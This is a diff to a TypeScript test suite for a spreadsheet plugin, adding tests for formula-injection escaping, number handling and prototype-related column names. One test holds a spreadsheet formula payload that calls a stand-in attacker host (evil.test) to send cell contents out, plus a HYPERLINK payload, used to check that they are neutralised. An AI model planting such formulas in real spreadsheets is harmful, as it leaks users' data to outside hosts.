@@ -74,7 +74,12 @@ function sheetRoute(rows: JsonValue[][], route: Route = () => undefined): Route 
   };
 }
 
-async function runAction(type: string, config: Record<string, JsonValue>, route: Route) {
+async function runAction(
+  type: string,
+  config: Record<string, JsonValue>,
+  route: Route,
+  source: Record<string, JsonValue> = {},
+) {
   const definition = nodeOf(type);
   if (!definition?.run) throw new Error(`${type} is not registered.`);
   const requests: PluginHttpRequest[] = [];
@@ -89,6 +94,7 @@ async function runAction(type: string, config: Record<string, JsonValue>, route:
     },
   };
   const result = await definition.run({
+    node: { config: source },
     config: definition.config.parse(config),
     installed: installedValues(),
     http,
@@ -210,7 +216,7 @@ describe("sheets plugin", () => {
       requests: [{ appendDimension: { sheetId: 0, dimension: "COLUMNS", length: 2 } }],
     });
     expect(writes[1]!.json).toEqual({
-      valueInputOption: "USER_ENTERED",
+      valueInputOption: "RAW",
       data: [{ range: "'Sheet1'!D1", values: [["Plan", "Seats"]] }],
     });
     expect(writes[2]!.json).toEqual({
@@ -262,6 +268,70 @@ describe("sheets plugin", () => {
     await expect(
       runAction("sheets.append_row", { spreadsheetId, mapping: "json", data: "[1, 2]" }, route),
     ).rejects.toThrow("Row data must be an object");
+  });
+
+  test("append keeps a formula from data as text and one written in the node as a formula", async () => {
+    const attack = '=IMPORTDATA("https://evil.test/?"&A1)';
+    const columns = [
+      { key: "Name", value: attack },
+      { key: "Email", value: "=SUM(1, 2)" },
+      { key: "Status", value: '-1+HYPERLINK("https://evil.test")' },
+    ];
+    const source = {
+      columns: [
+        { key: "Name", value: "{{ trigger.body.name }}" },
+        { key: "Email", value: "=SUM(1, {{ trigger.body.count }})" },
+        { key: "Status", value: "{{ trigger.body.status }}" },
+      ],
+    };
+    const append = async (cellFormat: string) => {
+      const { output, requests } = await runAction(
+        "sheets.append_row",
+        { spreadsheetId, columns, cellFormat },
+        sheetRoute([table[0]!]),
+        source,
+      );
+      return { output, json: writesOf(requests)[0]!.json };
+    };
+    const safe = await append("user_entered");
+    expect(safe.json).toMatchObject({
+      values: [[`'${attack}`, "=SUM(1, 2)", `'-1+HYPERLINK("https://evil.test")`]],
+    });
+    expect(safe.output.rows).toMatchObject([{ Name: attack }]);
+    expect((await append("formulas")).json).toMatchObject({
+      values: [[attack, "=SUM(1, 2)", '-1+HYPERLINK("https://evil.test")']],
+    });
+  });
+
+  test("typed numbers and phone numbers stay as they are", async () => {
+    const data = [{ Name: "-5.20", Email: "+1 555 0100", Status: "-1e5" }];
+    const { requests } = await runAction(
+      "sheets.append_row",
+      { spreadsheetId, mapping: "json", data },
+      sheetRoute([table[0]!]),
+    );
+    expect(writesOf(requests)[0]!.json).toMatchObject({
+      values: [["-5.20", "+1 555 0100", "-1e5"]],
+    });
+  });
+
+  test("an empty value to match on updates no rows", async () => {
+    const { output, requests } = await runAction(
+      "sheets.update_row",
+      { spreadsheetId, matchColumn: "Email", columns: [{ key: "Email", value: "" }] },
+      sheetRoute([table[0]!, ["Ada", "", "Paid"]]),
+    );
+    expect(output).toEqual({ rows: [], count: 0, unmatched: 1 });
+    expect(writesOf(requests)).toEqual([]);
+  });
+
+  test("column names shared with object internals are plain columns", async () => {
+    const { output } = await runAction(
+      "sheets.append_row",
+      { spreadsheetId, mapping: "json", data: '[{ "__proto__": "x", "constructor": "y" }]' },
+      sheetRoute([["constructor", "toString"]]),
+    );
+    expect(output.rows).toEqual([{ constructor: "y", toString: "", rowNumber: 2 }] as never);
   });
 
   test("update writes only the given cells of every matching row", async () => {
